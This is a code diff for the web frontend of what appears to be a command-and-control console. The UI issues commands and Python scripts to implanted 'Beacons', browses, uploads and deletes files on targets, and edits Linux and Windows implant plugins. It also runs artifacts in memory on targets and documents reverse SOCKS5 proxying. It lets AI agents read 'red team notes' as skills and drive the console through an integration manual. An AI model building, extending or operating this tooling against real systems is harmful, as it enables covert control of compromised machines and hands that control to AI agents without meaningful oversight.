+        <Panel title="命令终端" eyebrow="EXECUTION" right={<div className="quick-buttons"><span className="micro">{beacon.protocol} · {beacon.platform}</span><button className="ghost" onClick={clearTerminal} title="仅清空当前终端显示，不删除服务端任务历史">清屏</button></div>} className="terminal-panel">
           <LineFilter entries={outputs} filter={filter} setFilter={setFilter} nextFilter={nextFilter} setNextFilter={setNextFilter} />
-          <div className="terminal" ref={terminalRef} onScroll={onTerminalScroll}>{terminalEntries.map(entry => <div key={entry.id} className={`terminal-entry ${entry.history ? 'history-entry' : ''}`}><div className="cmdline"><span>{entry.history ? '↺' : 'λ'}</span><code>{entry.cmd}</code></div>{entry.status && <div className="task-status">{entry.status}</div>}<pre>{displayOutput(entry)}</pre></div>)}{parallelTaskCount > 0 && <div className="terminal-entry"><div className="cmdline"><span>◌</span><code>并行任务 {parallelTaskCount} 个执行中…</code></div></div>}</div>
+          <div className="terminal" ref={terminalRef} onScroll={onTerminalScroll}>{terminalEntries.map(entry => <div key={entry.id} className={`terminal-entry ${entry.history ? 'history-entry' : ''}`}><div className="cmdline"><span>{entry.history ? '↺' : 'λ'}</span><code>{entry.cmd}</code></div>{entry.status && <div className="task-status">{entry.status}{isActiveTaskEntry(entry) && <button className="terminal-cancel" onClick={() => cancelTrackedTask(entry)}>取消任务</button>}</div>}<pre>{displayOutput(entry)}</pre></div>)}{parallelTaskCount > 0 && <div className="terminal-entry"><div className="cmdline"><span>◌</span><code>并行任务 {parallelTaskCount} 个执行中…</code></div></div>}</div>
           <div className="cmd-input-wrap">
             {showSuggest && input.trim() && suggestions.length > 0 && <div className="suggestions">{suggestions.map(s => <button key={s} onClick={() => { setInput(/^help\s+/i.test(input.trim()) ? `help ${s} ` : `${s} `); setShowSuggest(false) }}>{s}</button>)}</div>}
-            <div className="cmd-input"><span>λ</span><input value={input} title="按 ESC 临时隐藏或恢复补全候选" placeholder="输入命令，如 ls /tmp、ps、exec id；help lls 查看插件说明" onChange={e => { const value = e.target.value; setInput(value); setShowSuggest(value.trim().length > 0); setHistoryIndex(-1) }} onKeyDown={handleCommandInputKeyDown} /><button className="primary" onClick={() => runCommand()} disabled={busy}>执行</button><button className="ghost danger" onClick={stopQueue} disabled={stopBusy}>急停</button></div>
-            <div className="hint">Tab 补全 · ↑/↓ 本地命令历史 · 支持连续下发并行任务 · 输入 help &lt;插件&gt; 查看中文说明（不下发载荷）{parallelTaskCount > 0 ? ` · 并行执行中 ${parallelTaskCount}` : ''} · 正则筛选仅影响显示{queueMsg && <span className="queue-stop-msg"> · {queueMsg}</span>}</div>
+            <div className="cmd-input"><span>λ</span><input value={input} title="按 ESC 临时隐藏或恢复补全候选" placeholder="输入命令，如 ls /tmp、ps、exec id；help lls 查看插件说明" onChange={e => { const value = e.target.value; setInput(value); setShowSuggest(value.trim().length > 0); setHistoryIndex(-1) }} onKeyDown={handleCommandInputKeyDown} /><button className="primary" onClick={() => runCommand()}>执行</button><button className="ghost danger" onClick={stopQueue} disabled={stopBusy}>急停</button></div>
+            <div className="hint">Tab 补全 · ↑/↓ 本地命令历史 · 支持连续下发并行任务 · 输入 help &lt;插件&gt; 查看中文说明（不下发载荷）· clear 清屏{parallelTaskCount > 0 ? ` · 并行执行中 ${parallelTaskCount}` : ''} · 正则筛选仅影响显示{queueMsg && <span className="queue-stop-msg"> · {queueMsg}</span>}</div>
           </div>
         </Panel>
         <Panel title="Python 脚本下发" eyebrow="LOCAL PYTHON CLIENT" right={<span className="micro">脚本不落目标磁盘</span>} className="python-panel">
           <div className="script-toolbar"><input value={pyName} onChange={e => setPyName(e.target.value)} placeholder="模板名称" /><select value={templateName} onChange={e => { setTemplateName(e.target.value); if (e.target.value) applyTemplate(e.target.value) }}><option value="">选择本地模板</option>{templates.map(item => <option key={item.name} value={item.name}>{item.name}</option>)}</select><button className="ghost" onClick={deleteTemplate} disabled={!templateName}>删除模板</button></div>
           <PythonEditor value={pyScript} onChange={setPyScript} className="python-editor-syntax" height="280px" />
-          <div className="modal-actions"><button className="ghost" onClick={savePythonTemplate}>保存为本地模板</button><button className="primary" onClick={sendPython} disabled={busy}>下发 Python 脚本</button></div>
+          <div className="modal-actions"><button className="ghost" onClick={savePythonTemplate}>保存为本地模板</button><button className="primary" onClick={sendPython} disabled={pySubmitting || !pyScript.trim()}>{pySubmitting ? '下发中…' : '下发 Python 脚本'}</button></div>
           {templateMsg && <div className="hint">{templateMsg}</div>}
         </Panel>
       </div>
@@ -2774,11 +3288,13 @@ except Exception as exc:
           <div className="quick-all-list">{filteredQuickItems.map(item => <button key={`${item.moduleLabel}:${item.label}`} className="quick-all-row" onClick={() => openQuick(item)}><span className="quick-category">{item.moduleLabel}</span><strong>{item.label}</strong><code>{item.command}</code></button>)}{!filteredQuickItems.length && <div className="empty">没有匹配的快速操作</div>}</div>
         </Panel>
         <Panel title="命令历史" eyebrow="LOCAL FILE HISTORY" className="history-panel" right={<button className="ghost" onClick={clearHistory}>清空</button>}>
-          <div className="history-list">{visibleHistory.map(item => <div className="history-row" key={item.id}><button className="history-select" onClick={() => { setInput(item.command); setTab('terminal') }}><span>{item.ts?.slice(5, 16)}</span><code>{item.command}</code><small>{item.kind}</small></button><button className="history-replay" onClick={() => runCommand(item.command)} disabled={busy}>↻ 再次下发</button></div>)}{!visibleHistory.length && <div className="empty">暂无本地历史</div>}</div>
-          <div className="hint">历史保存在本地客户端：<code>clients/local_data/history/</code>，每条命令一个 JSON 文件。</div>
+          <div className="history-list">{visibleHistory.map(item => <div className="history-row" key={item.id}><button className="history-select" onClick={() => { setInput(item.command); setTab('terminal') }}><span>{item.ts?.slice(5, 16)}</span><code>{item.command}</code><small>{item.kind}</small></button><button className="history-replay" onClick={() => runCommand(item.command)}>↻ 再次下发</button></div>)}{!visibleHistory.length && <div className="empty">暂无本地历史</div>}</div>
+          <div className="hint">最多显示最近 2000 条；超出高度可用滚轮上下滚动查看。历史保存在本地客户端：<code>clients/local_data/history/</code>，每条命令一个 JSON 文件。</div>
         </Panel>
       </div>
-    </div> : tab === 'files' ? <>
+    </div>
+    </KeepAlivePane>
+    <KeepAlivePane active={tab === 'files'} baseClass="beacon-tab-pane">
       <div className="file-edit-workspace">
       <Panel title="文件浏览器" eyebrow="DIRECTORY" className="file-panel" right={<div className="quick-buttons"><button className="ghost" onClick={openCreateFile} disabled={busy}>＋ 新建文件</button><label className="file-upload">上传<input type="file" onChange={e => { const file = e.target.files?.[0]; e.target.value = ''; uploadToTarget(file) }} /></label><button className="ghost" onClick={() => loadDir(path)} disabled={busy}>刷新</button></div>}>
         <div className="path-row"><button className="ghost" onClick={() => loadDir(path === '/' ? '/' : path.split('/').slice(0, -1).join('/') || '/')}>↑</button><input value={path} onChange={e => setPath(e.target.value)} onKeyDown={e => e.key === 'Enter' && loadDir(path)} /><button className="ghost" onClick={() => loadDir(path)}>打开</button></div>
@@ -2825,10 +3341,11 @@ except Exception as exc:
       </div>
       {deleteFileOpen && deleteTarget && <div className="modal-back"><div className="modal file-delete-modal"><div className="modal-head"><div><div className="eyebrow">DELETE REMOTE TARGET</div><h2>{deleteTarget.kind === 'dir' ? '删除目录' : '删除文件'}</h2><p className="micro">确认删除吗？删除后不可恢复，请确认目标路径。</p></div><button className="ghost" onClick={() => { setDeleteFileOpen(false); setDeleteTarget(null) }}>关闭</button></div><div className="file-delete-body"><span>目标{deleteTarget.kind === 'dir' ? '目录' : '文件'}</span><code>{deleteTarget.path || '—'}</code><p className="caution">{deleteTarget.kind === 'dir' ? '将递归删除该目录及其内部所有内容。确认后立即关闭弹窗，Beacon 执行成功并返回结果后自动刷新目录。' : '该操作会直接在当前 Beacon 上删除目标文件。确认后立即关闭弹窗，Beacon 执行成功并返回结果后自动刷新目录。'}</p></div><div className="modal-actions"><button className="ghost" onClick={() => { setDeleteFileOpen(false); setDeleteTarget(null) }}>取消</button><button className="ghost danger" onClick={deleteSelectedFile}>确认删除</button></div></div></div>}
       {createFileOpen && <div className="modal-back"><div className="modal file-create-modal"><div className="modal-head"><div><div className="eyebrow">CREATE REMOTE FILE</div><h2>新建文件</h2><p className="micro">在指定目录创建文本文件；同名文件会被覆盖。</p></div><button className="ghost" onClick={() => setCreateFileOpen(false)} disabled={createFileBusy}>关闭</button></div><div className="file-create-body"><label>目标目录 / 路径<input value={createFileDir} onChange={e => setCreateFileDir(e.target.value)} placeholder="例如 /tmp 或 ." /></label><label>文件名<input value={createFileName} onChange={e => setCreateFileName(e.target.value)} placeholder="例如 hello.txt" autoFocus /></label><div className="file-create-preview"><span>完整路径</span><code>{(() => { const dir = (createFileDir.trim() || '.').replace(/\/+$/, ''); const name = createFileName.trim().replace(/^\/+/, ''); return dir === '/' ? `/${name}` : `${dir}/${name}` })()}</code></div><label>文件内容<textarea className="file-create-content" value={createFileContent} onChange={e => setCreateFileContent(e.target.value)} placeholder="输入新文件内容…" spellCheck={false} /></label></div><div className="modal-actions"><button className="ghost" onClick={() => setCreateFileOpen(false)} disabled={createFileBusy}>取消</button><button className="primary" onClick={createTargetFile} disabled={createFileBusy || !createFileName.trim()}>{createFileBusy ? '创建中…' : '创建并写入'}</button></div></div></div>}
-    </> : <div className="beacon-control-page">{controlPanel}</div>}
+    </KeepAlivePane>
+    <KeepAlivePane active={tab === 'control'} baseClass="beacon-tab-pane"><div className="beacon-control-page">{controlPanel}</div></KeepAlivePane>
     {quickDialog && <div className="modal-back"><div className="modal quick-action-modal"><div className="modal-head"><div><div className="eyebrow">QUICK COMMAND / {quickDialog.command}</div><h2>{quickDialog.label}</h2><p className="dim">{quickDialog.description}</p></div><button className="ghost" onClick={() => setQuickDialog(null)}>关闭</button></div>
       <div className="quick-modal-body">
-        {quickDialog.params?.length > 0 ? <div className="quick-param-list">{quickDialog.params.map(param => <label key={param.key}><div className="quick-param-label"><span>{param.label}</span><small>{param.hint}</small></div><input type={param.type || 'text'} value={quickValues[param.key] ?? ''} onChange={e => setQuickValues(prev => ({ ...prev, [param.key]: e.target.value }))} autoFocus={quickDialog.params[0]?.key === param.key} /></label>)}</div> : <div className="quick-no-params">该命令不需要参数，点击执行后将发送到当前 Beacon 命令窗口。</div>}
+        {quickDialog.params?.length > 0 ? <div className="quick-param-list">{quickDialog.params.map((param, index) => <label key={param.key}><div className="quick-param-label"><span>{param.label}</span><small>{param.hint}</small></div>{param.type === 'select' ? <select value={String(quickValues[param.key] ?? '')} onChange={e => setQuickValues(prev => ({ ...prev, [param.key]: e.target.value }))} autoFocus={index === 0}>{(param.options || []).map(option => <option key={option.value} value={option.value}>{option.label || option.value}</option>)}</select> : param.type === 'checkbox' ? <input type="checkbox" className="quick-checkbox" checked={Boolean(quickValues[param.key])} onChange={e => setQuickValues(prev => ({ ...prev, [param.key]: e.target.checked }))} /> : param.type === 'textarea' ? <textarea value={quickValues[param.key] ?? ''} onChange={e => setQuickValues(prev => ({ ...prev, [param.key]: e.target.value }))} autoFocus={index === 0} /> : <input type={param.type === 'number' ? 'number' : 'text'} value={quickValues[param.key] ?? ''} onChange={e => setQuickValues(prev => ({ ...prev, [param.key]: e.target.value }))} autoFocus={index === 0} />}</label>)}</div> : <div className="quick-no-params">该命令不需要参数，点击执行后将发送到当前 Beacon 命令窗口。</div>}
         <div className="quick-command-preview"><span>即将下发</span><code>{quickCommand}</code></div>
       </div>
       <div className="modal-actions"><button className="ghost" onClick={() => setQuickDialog(null)}>取消</button><button className="primary" onClick={executeQuick} disabled={busy}>执行并发送到命令窗口</button></div>
@@ -2847,6 +3364,11 @@ function Plugins({ plugins, refresh }) {
   const [newName, setNewName] = useState('')
   const [newCommand, setNewCommand] = useState('')
   const [createMsg, setCreateMsg] = useState('')
+  const [viewMode, setViewMode] = useState('source')
+  const [helpInfo, setHelpInfo] = useState(null)
+  const [helpRaw, setHelpRaw] = useState('')
+  const [helpEditing, setHelpEditing] = useState(false)
+  const [helpMsg, setHelpMsg] = useState('')
   const serverPlugins = plugins.filter(p => p.kind === 'server')
   const transportPlugins = plugins.filter(p => p.kind === 'transport')
   const list = category === 'server' ? [...serverPlugins, ...transportPlugins] : plugins.filter(p => p.kind === 'implant' && p.platform === category)
@@ -2854,9 +3376,25 @@ function Plugins({ plugins, refresh }) {
   const windowsCount = plugins.filter(p => p.kind === 'implant' && p.platform === 'windows').length
   const serverCount = serverPlugins.length
   const transportCount = transportPlugins.length
+  const applyHelpDetail = (data, keepEditing = false) => {
+    setHelpInfo({
+      help: data?.help || {},
+      help_raw: data?.help_raw || '',
+      help_path: data?.help_path || '',
+      help_source: data?.help_source || data?.help?.help_source || data?.help?.source || '',
+      help_valid: data?.help_valid !== false,
+      help_error: data?.help_error || '',
+      help_exists: Boolean(data?.help_exists),
+      quick: Array.isArray(data?.quick) ? data.quick : (data?.help?.quick || []),
+    })
+    setHelpRaw(data?.help_raw || '')
+    if (!keepEditing) setHelpEditing(false)
+  }
   const openByName = async (targetKind, targetName) => {
     const data = await action('plugin.show', { kind: targetKind, name: targetName })
     setSelected({ kind: targetKind, name: targetName }); setSource(data.source); setName(targetName); setMsg('')
+    setViewMode('source'); setHelpEditing(false); setHelpMsg('')
+    applyHelpDetail(data)
   }
   const open = async (p) => openByName(p.kind, p.name)
   const save = async () => {
@@ -2865,11 +3403,37 @@ function Plugins({ plugins, refresh }) {
       if (selected.name !== name) await action('plugin.delete', { kind: selected.kind, name: selected.name })
       setSelected({ kind: selected.kind, name })
       setMsg('已保存并热重载')
+      const detail = await action('plugin.show', { kind: selected.kind, name })
+      applyHelpDetail(detail)
       await refresh()
     } catch (err) { setMsg(err.message) }
   }
+  const saveHelp = async () => {
+    let parsed
+    try {
+      parsed = JSON.parse(helpRaw)
+    } catch (err) {
+      setHelpMsg('Help JSON 解析失败：' + err.message)
+      return
+    }
+    try {
+      const data = await action('plugin.help.save', { kind: selected.kind, name: selected.name, help: parsed })
+      applyHelpDetail(data)
+      setHelpMsg('Help 已保存，快速操作将在约 1 秒内自动更新')
+      await refresh()
+    } catch (err) { setHelpMsg(err.message) }
+  }
+  const resetHelp = async () => {
+    try {
+      const data = await action('plugin.help.reset', { kind: selected.kind, name: selected.name })
+      applyHelpDetail(data)
+      setHelpMsg('已删除同目录 Help，回退到旧帮助或自动生成帮助')
+      await refresh()
+    } catch (err) { setHelpMsg(err.message) }
+  }
   const switchCategory = (nextCategory) => {
     setCategory(nextCategory); setSelected(null); setSource(''); setName(''); setMsg('')
+    setViewMode('source'); setHelpInfo(null); setHelpRaw(''); setHelpEditing(false); setHelpMsg('')
   }
   const startCreate = (mode) => {
     setCreateMode(mode); setNewName(''); setNewCommand(''); setCreateMsg('')
@@ -2904,7 +3468,31 @@ function Plugins({ plugins, refresh }) {
         <div className="plugin-category-note">{category === 'linux' ? '仅显示 Linux 植入插件' : category === 'windows' ? '仅显示 Windows 植入插件' : `服务端 ${serverCount} 个 · 传输 ${transportCount} 个`} · 共 {list.length} 个</div>
         <div className="plugin-list">{list.map(p => <button key={`${p.kind}:${p.name}`} className={`plugin-row ${selected?.name === p.name && selected?.kind === p.kind ? 'active' : ''}`} onClick={() => open(p)}><span className="plugin-kind">{p.kind === 'server' ? '服务端' : p.kind === 'transport' ? '传输' : p.platform === 'linux' ? 'Linux' : p.platform === 'windows' ? 'Windows' : '植入'}</span><strong>{p.display_name || p.name}</strong><code>{p.commands?.join(', ') || p.name}</code>{p.error && <small className="error">{p.error}</small>}</button>)}{!list.length && <div className="empty">当前分类暂无插件</div>}</div>
       </Panel>
-      <Panel title={selected ? `${selected.kind} / ${selected.name}` : '插件源码'} eyebrow="EDITOR">{selected ? <><input className="plugin-name" value={name} onChange={e => setName(e.target.value)} /><PythonEditor value={source} onChange={setSource} className="plugin-editor-syntax" height="600px" /><div className="modal-actions"><button className="ghost" onClick={() => open(selected)}>还原</button><button className="primary" onClick={save}>保存并热重载</button></div></> : <div className="empty">选择左侧插件查看源码，或点击“新建插件”。</div>}</Panel>
+      <Panel title={selected ? `${selected.kind} / ${selected.name}${viewMode === 'help' ? ' · Help' : ''}` : '插件源码'} eyebrow="EDITOR" right={selected ? <div className="quick-buttons plugin-editor-tabs"><button className={`ghost ${viewMode === 'source' ? 'active' : ''}`} onClick={() => setViewMode('source')}>插件源码</button><button className={`ghost ${viewMode === 'help' ? 'active' : ''}`} onClick={() => { setViewMode('help'); setHelpEditing(false); setHelpMsg('') }}>查看 Help</button></div> : null}>{selected ? (viewMode === 'source' ? <><input className="plugin-name" value={name} onChange={e => setName(e.target.value)} /><PythonEditor value={source} onChange={setSource} className="plugin-editor-syntax" height="600px" /><div className="modal-actions"><button className="ghost" onClick={() => open(selected)}>还原</button><button className="primary" onClick={save}>保存并热重载</button></div></> : <div className="plugin-help-view">
+        <div className="plugin-help-toolbar">
+          <span className={`help-source-badge ${helpInfo?.help_source === 'sidecar_help' ? 'sidecar' : ''}`}>{helpInfo?.help_source === 'sidecar_help' ? '同目录 Help' : helpInfo?.help_source === 'server_help_catalog' ? '旧中央帮助' : '自动生成帮助'}</span>
+          <code title={helpInfo?.help_path || ''}>{helpInfo?.help_path || '—'}</code>
+          <div className="quick-buttons">
+            {!helpEditing && <button className="ghost" onClick={() => { setHelpRaw(helpInfo?.help_raw || ''); setHelpEditing(true); setHelpMsg('') }}>编辑 Help</button>}
+            {!helpEditing && helpInfo?.help_exists && <button className="ghost danger" onClick={resetHelp}>删除同目录 Help</button>}
+          </div>
+        </div>
+        {helpMsg && <Banner text={helpMsg} />}
+        {helpInfo?.help_valid === false && helpInfo?.help_error && <Banner text={`Help 文件无效：${helpInfo.help_error}`} tone="error" />}
+        {helpEditing ? <>
+          <div className="hint">直接编辑同目录 <code>{helpInfo?.help_path || '<插件名>.help.json'}</code>；valid 后点击“保存 Help”，保存成功即热更新 Help、AI 查询和快速操作。</div>
+          <textarea className="help-json-editor" value={helpRaw} onChange={e => setHelpRaw(e.target.value)} spellCheck={false} />
+          <div className="modal-actions"><button className="ghost" onClick={() => { setHelpEditing(false); setHelpRaw(helpInfo?.help_raw || ''); setHelpMsg('') }}>取消</button><button className="primary" onClick={saveHelp}>保存 Help</button></div>
+        </> : <>
+          {!helpInfo?.help_exists && <div className="hint">当前还没有同目录 Help 文件；点击“编辑 Help”并保存后会创建 {helpInfo?.help_path || '<插件名>.help.json'}。保存前快速操作使用旧帮助或自动帮助。</div>}
+          <div className="plugin-help-summary"><span className="micro">SUMMARY</span><strong>{helpInfo?.help?.summary || '—'}</strong></div>
+          <div className="plugin-help-usage"><span className="micro">USAGE</span><code>{helpInfo?.help?.usage || '—'}</code></div>
+          <div className="plugin-help-section"><div className="subhead"><span>参数</span><small>{(helpInfo?.help?.args || []).length}</small></div>{(helpInfo?.help?.args || []).length ? <div className="plugin-help-args">{(helpInfo?.help?.args || []).map(arg => <div className="plugin-help-arg-row" key={arg.name}><code>{arg.name}</code><strong>{arg.label || arg.name}</strong><span>{arg.description || arg.hint || '—'}</span><small>{arg.required ? '必填' : '可选'} · {arg.type || 'text'}</small></div>)}</div> : <div className="empty">没有声明参数</div>}</div>
+          <div className="plugin-help-section"><div className="subhead"><span>示例</span><small>{(helpInfo?.help?.examples || []).length}</small></div>{(helpInfo?.help?.examples || []).length ? <pre className="plugin-help-examples">{(helpInfo?.help?.examples || []).join('\n')}</pre> : <div className="empty">暂无示例</div>}</div>
+          {helpInfo?.help?.notes && <div className="plugin-help-section"><div className="subhead"><span>注意事项</span></div><div className="hint">{helpInfo.help.notes}</div></div>}
+          <div className="plugin-help-section"><div className="subhead"><span>快速操作预览</span><small>{(helpInfo?.quick || []).length}</small></div>{(helpInfo?.quick || []).length ? <div className="plugin-help-quick-list">{(helpInfo.quick || []).map((quick, index) => <div className="plugin-help-quick-row" key={`${quick.module||'other'}:${quick.label}:${index}`}><span className="quick-category">{quick.module_label || quick.module || '其他'}</span><strong>{quick.label}</strong><code>{quick.command_template}</code><small>{(quick.params || []).map(param => `${param.label || param.name}(${param.type || 'text'})`).join(' · ') || '无参数'}</small></div>)}</div> : <div className="empty">该 Help 尚未声明 quick 快速操作</div>}</div>
+        </>}
+      </div>) : <div className="empty">选择左侧插件查看源码与 Help，或点击“新建插件”。</div>}</Panel>
     </div>
     {createMode && <div className="modal-back"><div className="modal plugin-create-modal"><div className="modal-head"><div><div className="eyebrow">PLUGIN TEMPLATE</div><h2>新建{category === 'linux' ? 'Linux 插件' : category === 'windows' ? 'Windows 插件' : serverKind === 'transport' ? '传输插件' : '服务端插件'}</h2></div><button className="ghost" onClick={() => setCreateMode('')}>关闭</button></div>
       <div className="create-form">
@@ -2948,7 +3536,7 @@ function AIGuide() {
   const [context, setContext] = useState(null)
   const [overrides, setOverrides] = useState(loadGuideOverrides)
   const [loadMsg, setLoadMsg] = useState('')
-  const [template, setTemplate] = useState(() => localStorage.getItem('pyexec_ai_guide_template_v2') || AI_GUIDE_TEXT)
+  const [template, setTemplate] = useState(() => localStorage.getItem('pyexec_ai_guide_template_v3') || AI_GUIDE_TEXT)
   const [draft, setDraft] = useState(template)
   const [editing, setEditing] = useState(false)
   const [markdownMode, setMarkdownMode] = useState(true)
@@ -2970,7 +3558,7 @@ function AIGuide() {
     return merged
   }, [context, overrides])
   const text = useMemo(() => renderAIGuide(template, mergedContext), [template, mergedContext])
-  const markdownText = useMemo(() => text.replace(/^([一二三四五六七八九十]+、.*)$/gm, '## $1'), [text])
+  const markdownText = useMemo(() => text.replace(/^([一二三四五六七八九十]+(?:-[A-Z])?、.*)$/gm, '## $1'), [text])
   const updateGuideContext = (key, value) => {
     const next = { ...overrides, [key]: value }
     setOverrides(next)
@@ -2979,11 +3567,11 @@ function AIGuide() {
   const guideValue = (key) => String(overrides[key] ?? context?.[key] ?? AI_GUIDE_DEFAULT[key.toUpperCase()] ?? '')
   const clearGuideOverrides = () => { setOverrides({}); localStorage.removeItem('pyexec_ai_guide_context'); setSaveMsg('已清空手填动态值，重新使用客户端自动获取值') }
   const startEdit = () => { setDraft(template); setEditing(true); setMarkdownMode(false); setSaveMsg('') }
-  const saveEdit = () => { setTemplate(draft); localStorage.setItem('pyexec_ai_guide_template_v2', draft); setEditing(false); setSaveMsg('教程模板已保存') }
+  const saveEdit = () => { setTemplate(draft); localStorage.setItem('pyexec_ai_guide_template_v3', draft); setEditing(false); setSaveMsg('教程模板已保存') }
   const cancelEdit = () => { setDraft(template); setEditing(false) }
-  const resetTemplate = () => { setDraft(AI_GUIDE_TEXT); setTemplate(AI_GUIDE_TEXT); localStorage.removeItem('pyexec_ai_guide_template_v2'); setSaveMsg('已恢复默认教程') }
+  const resetTemplate = () => { setDraft(AI_GUIDE_TEXT); setTemplate(AI_GUIDE_TEXT); localStorage.removeItem('pyexec_ai_guide_template_v3'); setSaveMsg('已恢复默认教程') }
   return <div className="page ai-guide-page">
-    <header className="page-head"><div><div className="eyebrow">AI INTEGRATION MANUAL</div><h1>AI 教程<span>_</span></h1><p>已更新至当前版本：覆盖文件内存执行、访问日志、端口转发、上线校验、插件 ID 与流程图功能说明；自动填入当前服务端地址和端口，Token 不会由接口返回。</p>{loadMsg && <span className="hint">动态上下文加载失败：{loadMsg}</span>}{saveMsg && <span className="hint">{saveMsg}</span>}</div>
+    <header className="page-head"><div><div className="eyebrow">AI INTEGRATION MANUAL</div><h1>AI 教程<span>_</span></h1><p>已更新至当前版本：覆盖 SOCKS5 反向代理配置/路由/排障、文件内存执行、访问日志、端口转发、上线校验、插件 ID 与流程图功能说明；自动填入当前服务端地址和端口，Token 不会由接口返回。</p>{loadMsg && <span className="hint">动态上下文加载失败：{loadMsg}</span>}{saveMsg && <span className="hint">{saveMsg}</span>}</div>
       <div className="ai-guide-actions">{editing ? <><button className="ghost" onClick={resetTemplate}>恢复默认</button><button className="ghost" onClick={cancelEdit}>取消</button><button className="primary" onClick={saveEdit}>保存教程</button></> : <><button className="ghost" onClick={() => setMarkdownMode(prev => !prev)}>{markdownMode ? '显示原文' : 'Markdown 渲染'}</button><button className="ghost" onClick={startEdit}>编辑教程</button><CopyButton text={text}>复制 AI 教程</CopyButton></>}</div>
     </header>
     <Panel title="动态上下文" eyebrow="AUTO FILL / MANUAL OVERRIDE" right={<button className="ghost" onClick={clearGuideOverrides}>清空手填值</button>}>
@@ -3439,10 +4027,12 @@ function Notebooks() {
   const [busy, setBusy] = useState(false)
   const [deleteArmed, setDeleteArmed] = useState(false)
   const [viewMode, setViewMode] = useState('notebook')
+  const [drawingVisited, setDrawingVisited] = useState(false)
   const auth = () => ({ 'X-Client-Key': sessionStorage.getItem('pyexec_token') || '' })
   const request = async (url, options = {}) => {
     const res = await fetch(url, { ...options, headers: { ...auth(), ...(options.headers || {}) } })
     const data = await res.json().catch(() => ({}))
+    if (res.status === 401) throw new Error('认证已失效：请返回连接页重新输入最新 Human Token')
     if (!res.ok) throw new Error(data.error || `HTTP ${res.status}`)
     return data
   }
@@ -3458,6 +4048,7 @@ function Notebooks() {
     } catch (err) { setMessage(err.message) }
   }
   useEffect(() => { load() }, [])
+  useEffect(() => { if (viewMode === 'drawing') setDrawingVisited(true) }, [viewMode])
   const saveCurrent = async () => {
     if (!selectedId) return true
     setBusy(true); setMessage('')
@@ -3499,7 +4090,7 @@ function Notebooks() {
   return <div className="page notebook-page">
     <header className="page-head"><div><div className="eyebrow">LOCAL NOTEBOOK / DRAWING</div><h1>记事本与绘图<span>_</span></h1><p>标准记事本、红队笔记与流程图 / 网络拓扑绘图统一管理；绘图每秒自动保存。</p>{message && <span className="hint">{message}</span>}</div>{viewMode === 'notebook' ? <button className="primary" onClick={() => setCreateOpen(true)} disabled={busy}>＋ 新建</button> : <span className="micro">绘图每秒自动保存</span>}</header>
     <div className="notebook-mode-bar"><button className={viewMode === 'notebook' ? 'active' : ''} onClick={() => setViewMode('notebook')}>记事本</button><button className={viewMode === 'drawing' ? 'active' : ''} onClick={() => setViewMode('drawing')}>绘图</button></div>
-    {viewMode === 'notebook' ? <>
+    <KeepAlivePane active={viewMode === 'notebook'} baseClass="notebook-view">
     <div className="notebook-layout">
       <Panel title="记事本列表" eyebrow="DOCUMENTS" className="notebook-list-panel" right={<span className="micro">{items.length}</span>}>
         <div className="notebook-split">
@@ -3517,7 +4108,8 @@ function Notebooks() {
       </Panel>
     </div>
     {createOpen && <div className="modal-back"><div className="modal notebook-create-modal"><div className="modal-head"><div><div className="eyebrow">NEW DOCUMENT</div><h2>新建什么？</h2><p className="micro">普通记事本用于日常记录；红队笔记可被 AI Agent 当作技能读取。</p></div><button className="ghost" onClick={() => setCreateOpen(false)}>关闭</button></div><div className="notebook-create-options"><button onClick={() => createNotebook('standard')}><strong>标准记事本</strong><span>普通 Markdown 文本记录</span></button><button className="redteam" onClick={() => createNotebook('redteam')}><strong>红队笔记</strong><span>可注入 AI Agent 作为红队 Skill</span></button></div></div></div>}
-    </> : <DrawingWorkspace />}
+    </KeepAlivePane>
+    <KeepAlivePane active={viewMode === 'drawing'} baseClass="notebook-view">{drawingVisited && <DrawingWorkspace />}</KeepAlivePane>
   </div>
 }
 
@@ -3859,6 +4451,7 @@ function DrawingWorkspace() {
       headers: { 'X-Client-Key': sessionStorage.getItem('pyexec_token') || '', ...(options.headers || {}) },
     })
     const data = await res.json().catch(() => ({}))
+    if (res.status === 401) throw new Error('认证已失效：请返回连接页重新输入最新 Human Token')
     if (!res.ok || data.ok === false) throw new Error(data.error || `HTTP ${res.status}`)
     return data
   }, [])
@@ -4571,7 +5164,7 @@ function DrawingWorkspace() {
   useEffect(() => {
     const id = setInterval(() => {
       if (selectedIdRef.current && hasChangesRef.current && !savingRef.current) void saveDrawingNow(true)
-    }, 2000)
+    }, 1000)
     return () => clearInterval(id)
   }, [saveDrawingNow])
 
@@ -5206,6 +5799,9 @@ function FileManagerPage({ beacons }) {
   const [accessSearch, setAccessSearch] = useState('')
   const [accessMethodFilter, setAccessMethodFilter] = useState('all')
   const [accessResultFilter, setAccessResultFilter] = useState('all')
+  const [accessPage, setAccessPage] = useState(1)
+  const [accessPageSize, setAccessPageSize] = useState(10)
+  const [accessPageInput, setAccessPageInput] = useState('1')
   const [dataPlaneForm, setDataPlaneForm] = useState({ host: '0.0.0.0', port: 61325, public_host: '', tls_enabled: false })
   const [ipDraft, setIpDraft] = useState('')
   const [importOpen, setImportOpen] = useState(false)
@@ -5218,6 +5814,7 @@ function FileManagerPage({ beacons }) {
   const [memexecArtifact, setMemexecArtifact] = useState(null)
   const [memexecBeacon, setMemexecBeacon] = useState('')
   const [memexecTimeout, setMemexecTimeout] = useState(60)
+  const [memexecArgs, setMemexecArgs] = useState('')
   const [memexecCompress, setMemexecCompress] = useState(true)
   const [memexecBusy, setMemexecBusy] = useState(false)
   const [ticketModal, setTicketModal] = useState(null)
@@ -5229,7 +5826,7 @@ function FileManagerPage({ beacons }) {
   const auth = () => ({ 'X-Client-Key': sessionStorage.getItem('pyexec_token') || '' })
   const onlineBeacons = beacons.filter(item => item.status === 'online')
   const loadAccessLogs = useCallback(async () => {
-    try { setAccessLogs((await action('data_plane.access_logs', { limit: 300 })) || []) } catch { /* keep previous logs */ }
+    try { setAccessLogs((await action('data_plane.access_logs', { limit: 1000 })) || []) } catch { /* keep previous logs */ }
   }, [])
   const clearAccessLogs = async () => {
     if (!accessLogs.length) return
@@ -5337,6 +5934,7 @@ function FileManagerPage({ beacons }) {
     setMemexecArtifact(artifact)
     setMemexecBeacon(onlineBeacons[0]?.id || '')
     setMemexecTimeout(60)
+    setMemexecArgs('')
     setMemexecCompress(true)
   }
   const memexecToBeacon = async () => {
@@ -5344,12 +5942,14 @@ function FileManagerPage({ beacons }) {
     setMemexecBusy(true); setMsg('')
     try {
       const artifactName = memexecArtifact.name || memexecArtifact.artifact_id
-      const result = await action('file.memexec', {
+      const memexecPayload = {
         beacon_id: memexecBeacon,
